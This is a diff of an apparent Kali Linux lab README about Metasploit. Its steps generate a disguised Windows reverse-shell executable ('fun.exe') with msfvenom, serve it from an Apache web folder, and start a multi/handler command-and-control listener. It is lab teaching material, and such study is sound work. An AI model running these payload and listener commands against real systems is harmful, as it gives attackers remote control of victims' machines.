@@ -26,45 +26,46 @@ Open terminal and try execute some kali linux commands
 Find the attackers ip address using ifconfig
 ## OUTPUT:
 
+![Alt text](img/01-ifconfig.png)
+## STARTING METASPLOIT
 
 
-Create a malicious executable file fun.exe using msfvenom command
+![Alt text](img/5-ifconfig.png)
+
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.2 -f exe > fun.exe
 ## OUTPUT:
-
+![Alt text](img/6-ifconfig.png)
 
 copy the fun.exe into the apache /var/www/html folder
 ## OUTPUT:
-
+![Alt text](img/7-ifconfig.png)
 
 Start apache server
 sudo systemctl apache2 start
 ## OUTPUT:
-
+![Alt text](img/4-ifconfig.png)
 
 Check the status of apache2
 ## OUTPUT:
 
-
+![Alt text](img/8-ifconfig.png)
 
 Invoke msfconsole:
 ## OUTPUT:
 
-
-
-
+![Alt text](img/9-ifconfig.png)
 Type help or a question mark "?" to see the list of all available commands you can use inside msfconsole.
 ## OUTPUT:
 
 
-
+![Alt text](img/10.png)
 Starting a command and control Server
 use multi/handler
 set PAYLOAD windows/meterpreter/reverse_tcp
 set LHOST 0.0.0.0
 
 ## OUTPUT:
-
+![Alt text](img/11.png)
 
 
 
